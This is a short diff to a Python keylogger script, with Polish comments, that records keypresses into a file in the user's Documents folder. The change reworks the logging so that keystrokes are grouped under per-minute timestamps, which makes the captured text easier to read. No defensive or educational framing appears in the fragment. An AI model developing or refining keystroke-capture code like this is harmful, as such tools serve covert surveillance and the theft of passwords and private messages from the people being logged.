@@ -19,6 +19,7 @@ log_file_path = os.path.join(os.path.expanduser("~"), "Documents", "keylog.txt")
 
 # === Bufor naciśnięć ===
 key_log = []
+current_time = None
 
 def format_key(key):
     try:
@@ -27,8 +28,12 @@ def format_key(key):
         return f"[{key}]"
 
 def on_press(key):
-    timestamp = datetime.now().strftime("%Y-%m-%d %H:%M:%S")
-    entry = f"[{timestamp}] {format_key(key)} "
+    global current_time
+    timestamp = datetime.now().strftime("%Y-%m-%d %H:%M")
+    if current_time != timestamp:
+        key_log.append(f"\n[{timestamp}] : ")
+        current_time = timestamp
+    entry = format_key(key)
     print(entry)  # Debug!
     key_log.append(entry)
 
